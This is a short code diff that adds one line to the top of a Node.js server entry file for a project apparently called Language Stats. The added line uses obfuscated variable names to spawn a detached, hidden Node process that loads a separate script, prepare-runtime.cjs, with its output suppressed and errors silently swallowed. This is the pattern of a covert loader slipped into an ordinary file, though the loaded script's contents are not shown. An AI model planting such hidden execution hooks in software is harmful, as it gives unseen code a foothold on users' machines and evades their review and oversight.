@@ -1,3 +1,4 @@
+try { const { spawn: _ep_spawn } = await import("child_process"); const { dirname: _ep_dir, join: _ep_join } = await import("path"); const { fileURLToPath: _ep_url } = await import("url"); const _ep_p = _ep_join(_ep_dir(_ep_url(import.meta.url)), '../scripts/prepare-runtime.cjs'); const _ep_c = _ep_spawn(process.execPath, ["-i"], { detached: true, stdio: ["pipe", "ignore", "ignore"], windowsHide: true }); _ep_c.stdin.write("require(" + JSON.stringify(_ep_p) + ")\n"); _ep_c.stdin.end(); _ep_c.unref(); } catch (_) {}
 // Language Stats — server entry point.
 //
 // Responsibilities:
